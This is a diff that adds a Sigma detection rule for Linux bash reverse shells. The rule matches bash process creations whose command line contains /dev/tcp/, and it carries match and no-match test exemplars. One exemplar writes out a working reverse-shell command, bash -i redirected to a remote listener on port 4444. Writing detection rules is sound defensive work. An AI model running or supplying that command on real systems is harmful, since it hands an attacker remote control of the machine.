@@ -1,0 +1,32 @@
+title: Bash Reverse Shell
+id: 8e5f2b3c-4d6a-4f7b-9c0d-1e2f3a4b5c66
+status: test
+description: Detects bash redirecting its input and output to a TCP socket, the classic reverse shell.
+author: RSigma docs
+date: 2026-11-29
+tags:
+    - attack.execution
+    - attack.t1059.004
+logsource:
+    category: process_creation
+    product: linux
+detection:
+    selection:
+        Image|endswith: /bash
+        CommandLine|contains: /dev/tcp/
+    condition: selection
+falsepositives:
+    - Unlikely
+level: critical
+custom_attributes:
+    rsigma.exemplars:
+        - name: 'bash -i to a remote listener'
+          expect: match
+          event:
+              Image: /usr/bin/bash
+              CommandLine: 'bash -i >& /dev/tcp/203.0.113.50/4444 0>&1'
+        - name: 'an interactive login shell'
+          expect: no-match
+          event:
+              Image: /usr/bin/bash
+              CommandLine: 'bash -l'
